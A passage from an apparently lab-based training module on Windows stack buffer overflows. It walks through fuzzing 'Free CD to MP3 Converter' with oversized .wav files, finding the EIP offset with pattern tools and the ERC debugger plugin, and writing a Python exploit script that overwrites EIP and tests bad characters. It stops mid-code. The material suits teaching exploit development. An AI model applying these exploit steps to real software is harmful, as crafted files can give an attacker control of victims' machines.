+<p>Depending on the program's size, there may be various input fields to fuzz. Examples of potential input fields include:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Field</strong></th>
+<th><strong>Example</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>Text Input Fields</code></td>
+<td>- Program's "license registration" field.<br>- Various text fields found in the program's preferences.</td>
+</tr>
+<tr>
+<td><code>Opened Files</code></td>
+<td>Any file that the program can open.</td>
+</tr>
+<tr>
+<td><code>Program Arguments</code></td>
+<td>Various arguments accepted by the program during runtime.</td>
+</tr>
+<tr>
+<td><code>Remote Resources</code></td>
+<td>Any files or resources loaded by the program on run time or on a certain condition.</td>
+</tr>
+</tbody>
+</table></div><p>These are the main parameters we usually fuzz, but many other parameters may be exploitable as well.</p>
+<p>As any program may have many of these types of parameters, and each may have to be fuzzed with various kinds of inputs, we should attempt to select parameters with the highest possibilities of overflows and start fuzzing them.  We should look for a field that expects a short input, like a field that sets the date, as the date is usually short so that the developers may expect a short input only.</p>
+<p>Another common thing we should look for is fields that are expected to be processed somehow, like the license number registration field, as it will probably be run on a specific function to test whether it is a correct license number. License numbers also tend to have a specific length so that developers may be expecting a certain length only, and if we provide a long enough input, it may overflow the input field.</p>
+<p>The same applies to opened files, as opened files tend to be processed after being opened. While developers may keep a very long buffer for opened files, certain files are expected to be shorter, like configuration files, and if we provide a long input, it may overflow the buffer. Certain file types tend to cause overflow vulnerabilities, like <code>.wav</code> files or <code>.m3u</code> files, due to the vulnerabilities in the libraries that process these types of files.</p>
+<p>With that in mind, let's start fuzzing some fields in our program.</p>
+<hr>
+<h2 id="section-3-h2-2" class="anchored">Fuzzing Text Fields</h2>
+<p>We go through the program's various menu items, and as we just mentioned, the license registration fields are always a good candidate for overflows, so let's start fuzzing them.</p>
+<p>Let's start by creating a very large text payload, like <code>10,000</code> characters, and input them into our field. We can get our text payload with python, as follows:</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\Users\htb<span class="hljs-literal">-student</span>\Desktop&gt; python <span class="hljs-literal">-c</span> <span class="hljs-string">"print('A'*10000)"</span>
+
+AAAAA...SNIP....AAAA
+</code></pre></div><p>Now we can copy our payload and paste it in both fields of the registration window, and click <code>Ok</code>:<br>
+<img class="md-image" src="../../assets/media/1e/1efccc977ff2f80f.webp" alt="Error message: 'Registration is not valid, please try again' in Free CD to MP3 Converter registration window." width="500" height="469" loading="lazy" decoding="async" data-full="../../assets/media/1e/1efccc977ff2f80f.webp" data-caption="Error message: 'Registration is not valid, please try again' in Free CD to MP3 Converter registration window."></p>
+<p>As we can see, the program does not crash and just tells us <code>Registration is not valid</code>.</p>
+<p><code>Try fuzzing other fields that accept a text input using the same above payload, and see if any of them causes the program to crash.</code></p>
+<hr>
+<h2 id="section-3-h2-3" class="anchored">Fuzzing Opened File</h2>
+<p>Now let's move to fuzzing the program with opened files. Both the program's <code>File</code> menu and clicking on the <code>Encode</code> button seem to accept <code>.wav</code> files, which is among the files that tend to cause overflows. So, let's try to fuzz the program with <code>.wav</code> files.</p>
+<p>First, we'll repeat what we did above to generate our text payload and write the output to a <code>.wav</code> file, as follows:</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\Users\htb<span class="hljs-literal">-student</span>\Desktop&gt; python <span class="hljs-literal">-c</span> <span class="hljs-string">"print('A'*10000, file=open('fuzz.wav', 'w'))"</span>
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: There are much more advanced methods of fuzzing parameters, by automatically sending various types of input fields and parameters to attempt and crash the program. In our case, we are starting with a basic example of a simple long string.</p>
+    </div>
+</div>
+<p>Now, while being attached to <code>x32dbg</code>, let's try to open our payload file, by clicking on the <code>Encode</code> icon:<br>
+<img class="md-image" src="../../assets/media/80/80cad99cb11d75ed.webp" alt="File selection window in Free CD to MP3 Converter, displaying 'fuzz.wav' on the desktop." width="534" height="505" loading="lazy" decoding="async" data-full="../../assets/media/80/80cad99cb11d75ed.webp" data-caption="File selection window in Free CD to MP3 Converter, displaying 'fuzz.wav' on the desktop."></p>
+<p>The program may get <code>paused</code> at some points of the debugging due to breakpoints or <code>INT3</code> instructions, so we can simply click on the <code>Run</code> button located at the top bar to continue the execution:
+<img class="md-image" src="../../assets/media/b5/b5df6d9c1073c50e.webp" alt="Paused at INT3 breakpoint 'TLS Callback 1' in filesyncshell.dll." width="770" height="21" loading="lazy" decoding="async" data-full="../../assets/media/b5/b5df6d9c1073c50e.webp" data-caption="Paused at INT3 breakpoint 'TLS Callback 1' in filesyncshell.dll.">
+<img class="md-image" src="../../assets/media/c5/c5ab4e68d13f22ed.webp" alt="Toolbar with folder, refresh, stop, play, and pause icons." width="168" height="30" loading="lazy" decoding="async" data-full="../../assets/media/c5/c5ab4e68d13f22ed.webp" data-caption="Toolbar with folder, refresh, stop, play, and pause icons."></p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Tip: If we want to skip breaking on the built in breakpoints, we can select <code>Options &gt; Preferences &gt; Events</code>, and un-tick everything under <code>Break on</code>. Once we do so, the program should stop breaking every time we run it, and will only break when we crash it on an overflow.</p>
+    </div>
+</div>
+<p>Once we open the file, we see that the program crashes, and the debugger pauses with a message saying <code>First chance exception on 41414141</code>:</p>
+<p><img class="md-image" src="../../assets/media/a9/a9a0f0f67ce0ee38.webp" alt="Paused at first chance exception on 41414141, code C0000005, access violation." width="770" height="21" loading="lazy" decoding="async" data-full="../../assets/media/a9/a9a0f0f67ce0ee38.webp" data-caption="Paused at first chance exception on 41414141, code C0000005, access violation."></p>
+<p>The message indicates that the program tried to execute the address <code>41414141</code>. In ASCII, the upper case <code>A</code> has hex code <code>0x41</code>, so it looks like the program tried to go to address <code>AAAA</code>, which means that we have successfully changed the <code>EIP</code> address.</p>
+<p>We can confirm that by checking the registers window on the top right:
+<img class="md-image" src="../../assets/media/b1/b165a45f38c9feb3.webp" alt="Register values with EAX as 00000000, EBX, ESI, EDI, and EIP as 41414141, and ESP pointing to a string of 'A's." width="497" height="198" loading="lazy" decoding="async" data-full="../../assets/media/b1/b165a45f38c9feb3.webp" data-caption="Register values with EAX as 00000000, EBX, ESI, EDI, and EIP as 41414141, and ESP pointing to a string of 'A's."></p>
+<p>As we can see, we indeed overwrote both <code>EBP</code> and <code>EIP</code>, and then the program tried to execute our overwritten <code>EIP</code> address.</p>
+<p>We can even check the stack on the bottom right window and see that our buffer is filled with <code>A</code>'s:</p>
+<p><img class="md-image" src="../../assets/media/e3/e357bd4ac33f0538.webp" alt="Memory addresses with values 41414141, pointer to SEH_Record." width="1009" height="204" loading="lazy" decoding="async" data-full="../../assets/media/e3/e357bd4ac33f0538.webp" data-caption="Memory addresses with values 41414141, pointer to SEH_Record."></p>
+<p>This shows that we are controlling the <code>EIP</code>, so we may exploit this vulnerability to execute the shellcode we write to memory.</p>
+<p>In the next section, we'll see how we can put a specific value in the <code>EIP</code>, by calculating how far it is into the stack and changing our payload to reflect that.</p>
+</div></section>
+<section class="lesson" id="section-4" data-section="4"><div class="lesson-kicker">Bagian 04</div><h1>Controlling EIP<a class="anchor" href="#section-4" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>So far, we have successfully fuzzed parameters and identified a vulnerable entry point. Our next step would be to precisely control what address gets placed in <code>EIP</code>, such that it gets executed when the program returns from the function with the <code>ret</code> instruction. To do so, we must first calculate our exact offset of <code>EIP</code>, which means how far away <code>EIP</code> is from the beginning of input. Once we know the offset, we can fill the buffer leading to <code>EIP</code> with any junk data and then place the instruction address we want to be executed at <code>EIP</code>'s location.</p>
+<hr>
+<h2 id="section-4-h2-1" class="anchored">EIP Offset</h2>
+<p>There are many tricks we can use to find the offset of <code>EIP</code> from our input. One way to do so is to send a buffer half-filled with <code>A</code>'s and half-filled with <code>B</code>'s, and then seeing which character fills <code>EIP</code>. If it gets filled with <code>0x41</code>'s, it would indicate it's in the first half, and if it gets filled with <code>0x42</code>, it would mean it's in the second half. Once we know which half <code>EIP</code> lies in, we can repeat the same procedure with that half and split it into two quarters, and so on, until we pinpoint exactly where <code>EIP</code> is.</p>
+<p>However, as we can imagine, this is not a very fast or efficient method to find the offset, and we would only use it in cases where the buffer is tens of thousands of characters in length, as we won't be able to use our second method in these types of cases. Even then, we would use the 'halves' method to find the general location of <code>EIP</code> in our buffer and then would use the second method to find its exact location.</p>
+<p>Another method of finding <code>EIP</code>'s offset is by using a unique pattern as our input and then seeing which values fill <code>EIP</code> to calculate precisely how far away it is from the beginning of our pattern. For example, we can send a pattern of sequential numbers, 'i.e. <code>12345678...</code>', and see which numbers would fill <code>EIP</code>. However, this is not a very practical method, as once numbers start getting larger, it would be difficult to know which number it is since it may be part of one number and part of another number. Furthermore, as numbers start getting 2 or 3 digits long, they would no longer indicate the actual offset since each number would fill multiple bytes. As we can see, using numbers as our pattern would not work.</p>
+<p>The best way to calculate the exact offset of <code>EIP</code> is through sending a unique, non-repeating pattern of characters, such that we can view the characters that fill <code>EIP</code> and search for them in our unique pattern. Since it's a unique non-repeating pattern, we will only find one match, which would give us the exact offset of <code>EIP</code>.</p>
+<p>Luckily, we don't have to manually code a script that creates this unique pattern or code another to find and calculate how far the value is from the beginning of the unique pattern. This is because numerous tools can do so, like <code>pattern_create</code> and <code>pattern_offset</code>, which are also included with the <code>ERC</code> plugin we installed earlier.</p>
+<hr>
+<h2 id="section-4-h2-2" class="anchored">Creating Unique Pattern</h2>
+<p>We can generate a unique pattern with <code>pattern_create</code> either in our <code>PwnBox</code> instance or right within our debugger <code>x32dbg</code> with the <code>ERC</code> plugin. To do so in <code>PwnBox</code>, we can use the following command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">/usr/bin/msf-pattern_create -l 5000
+
+Aa0Aa1Aa2...SNIP...3Gk4Gk5Gk
+</code></pre></div><p>We can now feed this buffer to our program as a <code>.wav</code> file. However, it's always easier to do everything in Windows to avoid jumping between two VMs. So, let's see how we can get the same pattern with <code>ERC</code>.</p>
+<p>If we use the <code>ERC --help</code> command, we see the following guidance:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">--Pattern
+Generates a non repeating pattern. A pattern of pure ASCII characters can be generated up to 20277 and up to  
+66923 if special characters are used. The offset of a particular string can be found inside the pattern by 
+providing a search string (must be at least 3 chars long).
+    Pattern create: ERC --pattern &lt;create | c&gt; &lt;length&gt;
+    Pattern offset: ERC --pattern &lt;offset | o&gt; &lt;search string&gt;
+</code></pre></div><p>As we can see, we can use <code>ERC --pattern c 5000</code> to get our pattern. So, let's use this command and see what we get:
+<img class="md-image" src="../../assets/media/e8/e8b8031fad41aa18.webp" alt="Debugger interface displaying ASCII data with hexadecimal values." width="1257" height="148" loading="lazy" decoding="async" data-full="../../assets/media/e8/e8b8031fad41aa18.webp" data-caption="Debugger interface displaying ASCII data with hexadecimal values."></p>
+<p>This pattern is the same pattern we got with the <code>msf-pattern_create</code> tool, so we can use either. We can now go to our Desktop to find the output saved to a file called <code>Pattern_Create_1.txt</code>. Now we can save the pattern in a <code>.wav</code> file and load it into our program. However, to do that, we'll start building our exploit, which we will keep developing and using for other parts of the buffer overflow exploitation process.</p>
+<hr>
+<h2 id="section-4-h2-3" class="anchored">Writing Our Exploit</h2>
+<p>We will write our exploit in Python3 since it contains built-in libraries to help us in this process, like <code>struct</code> and <code>requests</code>. We will also write each part of the exploitation process under its own function so that we don't have to jump between different exploit scripts and just call a different function for each part of the process.</p>
+<p>We can start by creating a new function with <code>def eip_offset():</code>, and then create our <code>payload</code> variable as a <code>bytes</code> object and paste between the parenthesis the <code>Ascii:</code> output from <code>Pattern_Create_1.txt</code>. So, we can click on the Windows Search bar at the bottom and write <code>IDLE</code>, which would open the Python3 editor, and then click <code>ctrl+N</code> to start writing a new python script where we can start writing our code. Our initial code should look as follows:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">def</span> <span class="hljs-title function_">eip_offset</span>():
+    payload = <span class="hljs-built_in">bytes</span>(<span class="hljs-string">"Aa0Aa1Aa2Aa3Aa4Aa5Aa6Aa7Aa8Aa9Ab0Ab1Ab2Ab3Ab4Ab5Ab6Ab7Ab8Ab9Ac0Ac1Ac2Ac3Ac4Ac5Ac6Ac7Ac8Ac"</span>
+                    ...<span class="hljs-property">SNIP</span>...
+                    <span class="hljs-string">"Gi3Gi4Gi5Gi6Gi7Gi8Gi9Gj0Gj1Gj2Gj3Gj4Gj5Gj6Gj7Gj8Gj9Gk0Gk1Gk2Gk3Gk4Gk5Gk"</span>,
+					<span class="hljs-string">"utf-8"</span>)
+</code></pre></div><p>Next, under the same <code>eip_offset()</code> function, we will write <code>payload</code> to a file called <code>pattern.wav</code>, by adding the following lines:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">    <span class="hljs-keyword">with</span> <span class="hljs-built_in">open</span>(<span class="hljs-string">'pattern.wav'</span>, <span class="hljs-string">'wb'</span>) <span class="hljs-keyword">as</span> f:
+        f.<span class="hljs-title function_ invoke__">write</span>(payload)
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note how we are always using bytes for our data, and use <code>'wb'</code> to write our pattern in bytes. This is because we should create our payload as it will be processed by the program, which in a buffer overflow exercise is in bytes, since it will be loaded into the stack as machine code in bytes.</p>
+    </div>
+</div>
+<p>Finally, we should call our <code>eip_offset()</code> function by adding the following line at the end. Otherwise, the function will not get run:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-function"><span class="hljs-title">eip_offset</span><span class="hljs-params">()</span></span>
+</code></pre></div><p>Now, we can save this exploit to our Desktop as <code>win32bof_exploit.py</code>, and run it. To run it while still in our <code>IDLE</code>, we can click on <code>Run &gt; Run Module</code>, or click <code>F5</code>:
+<img class="md-image" src="../../assets/media/93/93ef89623a5f045f.webp" alt="IDLE Shell 3.9.4 showing restart of win32bof_exploit.py script." width="665" height="312" loading="lazy" decoding="async" data-full="../../assets/media/93/93ef89623a5f045f.webp" data-caption="IDLE Shell 3.9.4 showing restart of win32bof_exploit.py script."></p>
+<p>Once we do, we will see the new file <code>pattern.wav</code> on our Desktop.</p>
+<hr>
+<h2 id="section-4-h2-4" class="anchored">Calculating EIP Offset</h2>
+<p>Now that we have our pattern saved into a <code>.wav</code> file, we can load it into our program. We should ensure that the program is running and is attached to <code>x32dbg</code>, and then we can open our file as we did in the previous section. We can click on the <code>restart</code> button in <code>x32dbg</code> to restart our program if our previous input had crashed it:<br>
+<img class="md-image" src="../../assets/media/6d/6d1fe93559890d05.webp" alt="Toolbar with folder, refresh, stop, play, pause, download, and reset icons." width="234" height="28" loading="lazy" decoding="async" data-full="../../assets/media/6d/6d1fe93559890d05.webp" data-caption="Toolbar with folder, refresh, stop, play, pause, download, and reset icons."></p>
+<p>Once we do, we should see that our program crashes due to the long input. Most importantly, we should see that the <code>EIP</code> register got overwritten with part of our unique pattern:
+<img class="md-image" src="../../assets/media/4e/4ecab561ee5aa89e.webp" alt="Registers with EAX as 00000000, EBX as 68463967, and ESP pointing to a string of characters." width="490" height="194" loading="lazy" decoding="async" data-full="../../assets/media/4e/4ecab561ee5aa89e.webp" data-caption="Registers with EAX as 00000000, EBX as 68463967, and ESP pointing to a string of characters."></p>
+<p>Now we can use the value of <code>EIP</code> to calculate the offset. We can once again do it in our <code>PwnBox</code> with <code>msf-pattern_offset</code> (the counterpart of <code>msf-pattern_create</code>), by using the hex value in <code>EIP</code>, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">/usr/bin/msf-pattern_offset -q 31684630
+
+[*] Exact match at offset 4112
+</code></pre></div><p>As we can see, it tells us that our <code>EIP</code> offset is <code>4112</code> bytes. We can also stay in the <code>Windows</code> VM and use <code>ERC</code> to calculate the same offset. First, we should get the ASCII value of the hex bytes found in <code>EIP</code>, by right-clicking on <code>EIP</code> and selecting <code>Modify Value</code>, or by clicking on <code>EIP</code> and then clicking Enter. Once we do, we will see various representations of the <code>EIP</code> value, with ASCII being the last one:
+<img class="md-image" src="../../assets/media/8c/8cfc7857aa9ddb37.webp" alt="Registers with EAX as 00000000, EBX as 68463967, and an edit window displaying expression 31684630 and ASCII 1hF0." width="492" height="196" loading="lazy" decoding="async" data-full="../../assets/media/8c/8cfc7857aa9ddb37.webp" data-caption="Registers with EAX as 00000000, EBX as 68463967, and an edit window displaying expression 31684630 and ASCII 1hF0."></p>
+<p>The hex value found in <code>EIP</code> represents the string <code>1hF0</code>. Now, we can use <code>ERC --pattern o 1hF0</code> to get the pattern offset:
+<img class="md-image" src="../../assets/media/76/7686626db6d9affa.webp" alt="Text showing 'ERC --Pattern' with a message: 'Value found reversed at position 4112 in pattern.' Below, a command: 'ERC --pattern o 1hF0' is displayed." width="714" height="102" loading="lazy" decoding="async" data-full="../../assets/media/76/7686626db6d9affa.webp" data-caption="Text showing 'ERC --Pattern' with a message: 'Value found reversed at position 4112 in pattern.' Below, a command: 'ERC --pattern o 1hF0' is displayed."></p>
+<p>We once again get <code>4112</code> bytes as our <code>EIP</code> offset.</p>
+<p>The <code>ERC</code> plugin can also find the offset automatically with the <code>ERC --findNRP</code> command, though it must be noted that this takes significantly longer depending on the size of RAM:</p>
+<p><img class="md-image" src="../../assets/media/16/16374953db736e3d.webp" alt="Registers EDI, ESI, EBX, ESP, EBP, and EIP overwritten with patterns at various positions in thread 8104. Command: ERC --findNRP." width="1080" height="171" loading="lazy" decoding="async" data-full="../../assets/media/16/16374953db736e3d.webp" data-caption="Registers EDI, ESI, EBX, ESP, EBP, and EIP overwritten with patterns at various positions in thread 8104. Command: ERC --findNRP."></p>
+<p>As we can see, it found the offset based on patterns found in various registers, each of which can be helpful in specific types of binary exploitation. For us, we are only interested in the <code>EIP</code> register, which it says has an offset of <code>4112</code> bytes, as we have seen previously.</p>
+<hr>
+<h2 id="section-4-h2-5" class="anchored">Controlling EIP</h2>
+<p>Our final step is to ensure we can control what value goes into <code>EIP</code>. Knowing the offset, we know exactly how far our <code>EIP</code> is from the start of the buffer. So, if we send <code>4112</code> bytes, the next 4 bytes would be the ones that fill <code>EIP</code>.</p>
+<p>Let's add another function, <code>eip_control()</code>, to our <code>win32bof_exploit.py</code> and create an <code>offset</code> variable with the offset we found. Then, we'll create a <code>buffer</code> variable with a string of <code>A</code> bytes as long as our offset to fill the buffer space, and an <code>eip</code> variable with the value we want <code>EIP</code> to be, which we will use as <code>4</code> bytes of <code>B</code>. Finally, we'll add both to a <code>payload</code> variable and write it to <code>control.wav</code>, as follows:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">def</span> <span class="hljs-title function_">eip_control</span>():
+    offset = <span class="hljs-number">4112</span>
+    buffer = <span class="hljs-string">b"A"</span>*offset
+    eip = <span class="hljs-string">b"B"</span>*<span class="hljs-number">4</span>
+    payload = buffer + eip
+    
+    <span class="hljs-keyword">with</span> <span class="hljs-built_in">open</span>(<span class="hljs-string">'control.wav'</span>, <span class="hljs-string">'wb'</span>) <span class="hljs-keyword">as</span> f:
+        f.<span class="hljs-title function_ invoke__">write</span>(payload)
+
+eip_control()
+</code></pre></div><p>Splitting our payload into variables allows us to precisely control each part of the buffer and easily adapt it as we work on our exploit.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note how the last line now calls our new function <code>eip_control()</code>. In the future, we can simply change this line to execute the function we need. Since we are adding functions as we proceed with this module, our functions will be sorted in the order we need them.
+	  </p>
+    </div>
+</div>
+<p>We can now run our exploit to generate <code>control.wav</code> and load it into our program after restarting it in <code>x32dbg</code>. When our program crashes, we see the hex value <code>42424242</code>, which is the ASCII representation of <code>BBBB</code>:</p>
+<p><img class="md-image" src="../../assets/media/f6/f66d807fe4b38d1f.webp" alt="Registers EAX to EDI with values, EIP highlighted as 42424242." width="494" height="196" loading="lazy" decoding="async" data-full="../../assets/media/f6/f66d807fe4b38d1f.webp" data-caption="Registers EAX to EDI with values, EIP highlighted as 42424242."></p>
+<p>We see that we can control the exact value that goes into <code>EIP</code>, and we can swap the <code>B</code>'s in our exploit with the address we want, and the program should call it.</p>
+<p>Before we choose an address to call, we should first check if we should avoid any specific characters in our input, which we will discuss in the next section.</p>
+</div></section>
+<section class="lesson" id="section-5" data-section="5"><div class="lesson-kicker">Bagian 05</div><h1>Identifying Bad Characters<a class="anchor" href="#section-5" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Before we start to utilize the fact that we can control the <code>EIP</code> and subvert the program's execution flow, we need to determine any characters we should avoid using in our payload.</p>
+<p>As we are attacking an input parameter (an opened file in this case), the program is expected to process our input. So, depending on the processing each program executes on our input, certain characters may tell the program that it has reached the end of the input. This may happen even though it may not have reached the end of the input yet.</p>
+<p>For example, a very common bad character is a null byte <code>0x00</code>, used in Assembly as a string terminator, which tells the processor the string has ended. So, if our payload included a null byte, the program may stop processing our shellcode, thinking it has reached the end of it. This will cause our payload not to execute correctly, and our attack would fail. More examples are <code>0x0a</code> and <code>0x0d</code>, which are the new line <code>\n</code> and carriage return <code>\r</code>, respectively. If we were exploiting a buffer overflow in a string input that is expected to be a single line (like a license key), these characters would probably end our input prematurely, which would also cause our payload to fail.</p>
+<hr>
+<h2 id="section-5-h2-1" class="anchored">Generating All Characters</h2>
+<p>To identify bad characters, we have to send all characters after filling the <code>EIP</code> address, which is after <code>4112</code> + <code>4</code> bytes. We then check whether any of the characters got removed by the program or if our input got truncated prematurely after a specific character.</p>
+<p>To do this, we would need two files:</p>
+<ol>
+<li>A <code>.wav</code> file with all characters to load into the program</li>
+<li>A <code>.bin</code> file to compare with our input in memory</li>
+</ol>
+<p>We can use <code>ERC</code> to generate the <code>.bin</code> file and generate a list of all characters to create our <code>.wav</code> file. To do so, we can use the <code>ERC --bytearray</code> command:
+<img class="md-image" src="../../assets/media/30/300286027ee37049.webp" alt="Byte array from 00 to FF displayed in rows. Command: ERC --bytearray." width="1600" height="501" loading="lazy" decoding="async" data-full="../../assets/media/30/300286027ee37049.webp" data-caption="Byte array from 00 to FF displayed in rows. Command: ERC --bytearray."></p>
+<p>This also creates two files on our Desktop:</p>
+<ul>
+<li><code>ByteArray_1.txt</code>: Which contains the string of all characters we can use in our python exploit</li>
+<li><code>ByteArray_1.bin</code>: Which we can use with <code>ERC</code> later to compare with our input in memory</li>
+</ul>
+<hr>
+<h2 id="section-5-h2-2" class="anchored">Updating our exploit</h2>
+<p>The next step would be to generate a <code>.wav</code> file with the characters string generated by <code>ERC</code>. We will once again write a new function <code>bad_chars()</code>, and use a similar code to the <code>eip_control()</code> function, but will use the characters under <code>C#</code> in <code>ByteArray_1.txt</code>. We will create a new list of bytes <code>all_chars = bytes([])</code>, and paste the characters between the brackets. We will then write to <code>chars.wav</code> the same <code>payload</code> from <code>eip_control()</code>, and add after it <code>all_chars</code>. The final function would look as follows:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">def</span> <span class="hljs-title function_">bad_chars</span>():
+    all_chars = <span class="hljs-built_in">bytes</span>([
+        <span class="hljs-number">0x00</span>, <span class="hljs-number">0x01</span>, <span class="hljs-number">0x02</span>, <span class="hljs-number">0x03</span>, <span class="hljs-number">0x04</span>, <span class="hljs-number">0x05</span>, <span class="hljs-number">0x06</span>, <span class="hljs-number">0x07</span>,
+        ...<span class="hljs-property">SNIP</span>...
+        <span class="hljs-number">0xF8</span>, <span class="hljs-number">0xF9</span>, <span class="hljs-number">0xFA</span>, <span class="hljs-number">0xFB</span>, <span class="hljs-number">0xFC</span>, <span class="hljs-number">0xFD</span>, <span class="hljs-number">0xFE</span>, <span class="hljs-number">0xFF</span>
+    ])
+    
+    offset = <span class="hljs-number">4112</span>
+    buffer = <span class="hljs-string">b"A"</span>*offset
+    eip = <span class="hljs-string">b"B"</span>*<span class="hljs-number">4</span>
+    payload = buffer + eip + all_chars
+    
+    <span class="hljs-keyword">with</span> <span class="hljs-built_in">open</span>(<span class="hljs-string">'chars.wav'</span>, <span class="hljs-string">'wb'</span>) <span class="hljs-keyword">as</span> f:
+        f.<span class="hljs-title function_ invoke__">write</span>(payload)
+
+bad_chars()
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note how we added a <code>b</code> before <code>A</code> and <code>B</code> to turn them into bytes</p>
+    </div>
+</div>
+<p>We can now run our exploit with <code>F5</code> to generate the <code>chars.wav</code> file.</p>
+<hr>
+<h2 id="section-5-h2-3" class="anchored">Comparing our Input</h2>
+<p>Now we can restart our program in <code>x32dbg</code> and load <code>chars.wav</code> to it. Once we do, we can start comparing our input in memory and seeing whether any characters are missing. To do so, we can check the Stack pane on the bottom right of <code>x32dbg</code>, which should be aligned exactly at the beginning of our input:
+<img class="md-image" src="../../assets/media/f6/f6718c08c4fa107e.webp" alt="Memory addresses with values, including 00E8FB48 showing C0A83800 and repeated characters." width="520" height="68" loading="lazy" decoding="async" data-full="../../assets/media/f6/f6718c08c4fa107e.webp" data-caption="Memory addresses with values, including 00E8FB48 showing C0A83800 and repeated characters."></p>
+<p>We can now manually go through the stack line by line from right to left and ensure that all hex values are present, from <code>0x00</code> to <code>0xff</code>. As this may take a while, and we would entirely rely on our eyes, we may miss a character or two. So, we will once again utilize <code>ERC</code> to make the comparison for us. It will easily compare our input in memory to all characters.</p>
+<p>We must first copy the address of <code>ESP</code> since this is where our input is located. We can do this by right-clicking on it and selecting <code>Copy value</code>, or  clicking <code>[Ctrl + C]</code>:
+<img class="md-image" src="../../assets/media/59/59fcebd68d5b6202.webp" alt="Registers EAX to EDI with values, ESP highlighted as 0014F974." width="494" height="161" loading="lazy" decoding="async" data-full="../../assets/media/59/59fcebd68d5b6202.webp" data-caption="Registers EAX to EDI with values, ESP highlighted as 0014F974."></p>
+<p>Once we have the value of <code>ESP</code>, we can use <code>ERC --compare</code> and give it the <code>ESP</code> address and the location of the <code>.bin</code> file that contains all characters, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ERC --compare 0014F974 C:\Users\htb-student\Desktop\ByteArray_1.bin
+</code></pre></div><p>What this command will do is compare byte-by-byte both our input in <code>ESP</code> and all characters that we generated earlier in <code>ByteArray_1.bin</code>:
+<img class="md-image" src="../../assets/media/fe/fe0472114a2cc94f.webp" alt="Comparing memory region at 0x14F974 with file bytes, showing differences. Command: ERC --compare 0014F974 c:\Users\htb-student\Desktop\ByteArray_1.bin." width="1074" height="260" loading="lazy" decoding="async" data-full="../../assets/media/fe/fe0472114a2cc94f.webp" data-caption="Comparing memory region at 0x14F974 with file bytes, showing differences. Command: ERC --compare 0014F974 c:\Users\htb-student\Desktop\ByteArray_1.bin."></p>
+<p>As we can see, this places each byte from both locations next to each other to quickly spot any issues. The output we seek is where all bytes from both locations are the same, with no differences whatsoever. However, we see that after the first character, <code>00</code>, all remaining bytes are different. <code>This indicates that 0x00 truncated the remaining input, and hence it should be considered a bad character.</code></p>
+<hr>
+<h2 id="section-5-h2-4" class="anchored">Eliminating Bad Characters</h2>
+<p>Now that we have identified the first bad character, we should use <code>--bytearray</code> again to generate a list of all characters without the bad characters, which we can specify with <code>-bytes 0x00,0x0a,0x0d...etc.</code>. So, we will use the following command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ERC --bytearray -bytes 0x00
+</code></pre></div><p>Now, let's use this command with <code>ERC</code> again to generate the new file and use it to update our exploit:</p>
+<p><img class="md-image" src="../../assets/media/dc/dc18e72e18852bea.webp" alt="Byte array excluding 00, displayed in rows. Command: ERC --bytearray --bytes 0x00." width="1600" height="494" loading="lazy" decoding="async" data-full="../../assets/media/dc/dc18e72e18852bea.webp" data-caption="Byte array excluding 00, displayed in rows. Command: ERC --bytearray --bytes 0x00."></p>
+<p>As we can see, this time, it said <code>excluding: 00</code>, and the array table does not include <code>00</code> at the beginning. So, let's go to the generated output file <code>ByteArray_2.txt</code>, copy the new bytes under <code>C#</code>, and place them in our exploit, which should now look as follows:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">def</span> <span class="hljs-title function_">bad_chars</span>():
+    all_chars = <span class="hljs-built_in">bytes</span>([
+        <span class="hljs-number">0x01</span>, <span class="hljs-number">0x02</span>, <span class="hljs-number">0x03</span>, <span class="hljs-number">0x04</span>, <span class="hljs-number">0x05</span>, <span class="hljs-number">0x06</span>, <span class="hljs-number">0x07</span>, <span class="hljs-number">0x08</span>
